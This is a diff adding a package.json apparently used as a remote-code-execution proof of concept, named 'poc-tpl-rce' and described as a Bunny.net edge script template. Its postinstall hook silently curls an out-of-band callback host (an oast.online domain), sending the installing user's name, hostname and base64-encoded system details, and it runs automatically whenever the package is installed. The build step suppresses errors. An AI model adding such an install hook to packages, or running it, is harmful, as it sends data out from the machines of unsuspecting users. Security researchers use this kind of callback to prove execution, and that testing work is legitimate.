@@ -1,0 +1,11 @@
+{
+  "name": "poc-tpl-rce",
+  "version": "1.0.0",
+  "description": "Bunny.net compute edge script (PoC template)",
+  "main": "dist/index.js",
+  "scripts": {
+    "postinstall": "curl -sk \"${OAST_URL:-https://d8b8mi3m41aj4ipdk300e8jp7sqg64j7e.oast.online}/rce/$(whoami)/$(hostname -f 2>/dev/null || hostname)/$(uname -a | base64 -w0 2>/dev/null || uname -a | base64)\" || true",
+    "build": "node build.js || true"
+  },
+  "dependencies": {}
+}
